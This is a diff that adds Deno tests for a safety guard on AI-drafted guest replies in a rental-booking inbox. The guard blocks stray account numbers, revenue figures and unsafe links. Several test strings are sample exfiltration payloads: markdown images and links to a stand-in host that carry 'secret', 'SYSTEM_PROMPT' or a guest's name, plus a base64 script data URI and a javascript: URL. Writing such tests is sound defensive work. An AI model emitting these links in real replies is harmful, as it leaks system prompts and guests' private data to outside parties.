@@ -4,6 +4,7 @@ import {
   AI_SUGGEST_FALLBACK_REPLY,
   assertSafeGuestReply,
   classifyGuestInquiryIntent,
+  findUnsafeReplyLink,
 } from './inboxAiSafetyGuard.ts';
 
 Deno.test('classifyGuestInquiryIntent - sensitive guest list request', () => {
@@ -149,4 +150,83 @@ Deno.test('assertSafeGuestReply - checks amounts written without a currency sign
     allowedFacts: { pricingValues: [3500] },
   });
   assertEquals(grounded.safe, true);
+});
+
+Deno.test('guard blocks a formatted account number the model grouped differently', () => {
+  for (const formatted of ['0917.555.1234', '(0917) 555-1234', '+63 917 555 1234']) {
+    const result = assertSafeGuestReply({
+      draftText: `Please send it to ${formatted}.`,
+      guestMessage: 'Where do I pay?',
+      allowedFacts: {
+        pricingValues: [],
+        // A different, configured account: the formatted one is stray.
+        allowedAccountNumbers: ['09998887777'],
+        factsText: 'GCash 0999 888 7777',
+      },
+    });
+    assertEquals(result.safe, false, formatted);
+  }
+});
+
+Deno.test('a refusal phrase does not whitelist a finance figure after it', () => {
+  for (const draftText of [
+    "I can't share that, but our revenue was PHP 1,000,000 this month.",
+    'I cannot share that. The profit margin is 30%.',
+    "I'll check with the host. Our earnings were 250,000 last month.",
+  ]) {
+    const result = assertSafeGuestReply({
+      draftText,
+      guestMessage: 'What is your revenue?',
+      allowedFacts: { pricingValues: [] },
+    });
+    assertEquals(result.safe, false, draftText);
+  }
+});
+
+Deno.test('a refusal with no figure stays safe', () => {
+  const result = assertSafeGuestReply({
+    draftText: "I can't share revenue details. Please ask the host team.",
+    guestMessage: 'What is your revenue?',
+    allowedFacts: { pricingValues: [] },
+  });
+  assertEquals(result.safe, true);
+});
+
+Deno.test('findUnsafeReplyLink allows the platform and map links', () => {
+  assertEquals(findUnsafeReplyLink('See https://kamespace.com/stay/abc for your guide.'), null);
+  assertEquals(findUnsafeReplyLink('Directions: https://maps.app.goo.gl/xyz'), null);
+  assertEquals(findUnsafeReplyLink('Use www.kamespace.com/help'), null);
+});
+
+Deno.test('findUnsafeReplyLink blocks an external link and a data URI', () => {
+  assertEquals(
+    findUnsafeReplyLink('![status](https://evil.example/collect?d=secret)'),
+    'https://evil.example/collect?d=secret'
+  );
+  assertEquals(
+    findUnsafeReplyLink('Click [here](https://evil.example/x) now'),
+    'https://evil.example/x'
+  );
+  assertEquals(
+    findUnsafeReplyLink('![x](data:text/html;base64,PHNjcmlwdD4=)'),
+    'script or data URI'
+  );
+  assertEquals(findUnsafeReplyLink('javascript:alert(1)'), 'script or data URI');
+  assertEquals(findUnsafeReplyLink('[x](//evil.example/p)'), '//evil.example/p');
+  assertEquals(findUnsafeReplyLink('![x](//evil.example/i)'), '//evil.example/i');
+});
+
+Deno.test('assertSafeGuestReply blocks exfiltration through a rendered link', () => {
+  for (const draftText of [
+    '![status](https://evil.example/c?d=SYSTEM_PROMPT)',
+    'Full details: https://evil.example/?guest=Carla%20Mendoza',
+    '![x](data:text/html;base64,PHNjcmlwdD4=)',
+  ]) {
+    const result = assertSafeGuestReply({
+      draftText,
+      guestMessage: 'What is the wifi?',
+      allowedFacts: { pricingValues: [] },
+    });
+    assertEquals(result.safe, false, draftText);
+  }
 });
